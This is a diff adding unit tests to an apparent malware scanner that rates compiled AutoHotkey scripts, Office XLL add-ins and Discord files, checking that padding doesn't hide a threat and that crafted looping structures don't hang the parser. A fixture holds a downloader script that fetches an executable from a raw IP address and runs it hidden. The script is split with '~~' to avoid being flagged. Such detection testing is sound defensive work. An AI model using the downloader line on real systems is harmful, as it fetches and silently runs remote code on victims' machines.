@@ -4,6 +4,7 @@
 written to the disk; '~~' splits telling words."""
 import lzma
 import struct
+import time
 import unittest
 
 from tests import _env  # noqa: F401
@@ -108,6 +109,34 @@ class AddIns(unittest.TestCase):
         bad = P('#NoTrayIcon\nUrlDown~~loadToFile, http://45.83.12.9/a.exe, %A_Temp%\\a.exe\nR~~un, %A_Temp%\\a.exe,, Hide\n').encode()
         fine = rate('a.exe', program([(10, '>AUTOHOTKEY SCRIPT<', b'#Persistent\n^!n::Run, notepad.exe\nreturn\n')]))[0]
         self.assertGreaterEqual(rate('a.exe', program([(10, '>AUTOHOTKEY SCRIPT<', bad)]))[0], max(45, fine + 20))
+
+    def test_what_lies_behind_the_program_changes_nothing(self):
+        bad = P('#NoTrayIcon\nUrlDown~~loadToFile, http://45.83.12.9/a.exe, %A_Temp%\\a.exe\nR~~un, %A_Temp%\\a.exe,, Hide\n').encode()
+        for name in ('>AUTOHOTKEY SCRIPT<', 'A'):
+            data = program([(10, name, b'; <COMPILER: v1.1>\n' + bad)])
+            alone = rate('a.exe', data)[0]
+            self.assertGreaterEqual(alone, 45)
+            for more in (b'\0' * 16, b'x' * 700):
+                self.assertGreaterEqual(rate('a.exe', data + more)[0], 45, (name, len(more)))
+
+    def test_lists_that_lead_back_to_themselves(self):
+        data = bytearray(program([(10, 'A', b'x' * 20000)]))
+        lo, hi = E.resource_part(bytes(data))
+        data[lo:lo + 16] = struct.pack('<IIHHHH', 0, 0, 0, 0, 0, 2000)
+        for k in range(2000):
+            struct.pack_into('<II', data, lo + 16 + 8 * k, 10, 0x80000000)
+        start = time.perf_counter()
+        A.resources(bytes(data), (lo, hi))
+        for text in (b'/*' * 60000, b'\n' * 60000 + b'x', b'/*x' * 40000):
+            A.start_of_discord(CORE, text)
+        self.assertLess(time.perf_counter() - start, 5)
+        self.assertTrue(A.start_of_discord(CORE, b"require('./core.asar/*'); other();"))
+
+    def test_what_could_not_be_opened_is_said(self):
+        r = E.new_result('a.xll')
+        r['name'] = 'a.xll'
+        E.office_addin(r, program([('ASSEMBLY_LZMA', 'PAY', b'no such packing')]), E.new_ctx(), 0)
+        self.assertTrue(r['incomplete'])
 
     def test_damaged_ones(self):
         data = program([('ASSEMBLY_LZMA', 'PAY', b'no such packing')])
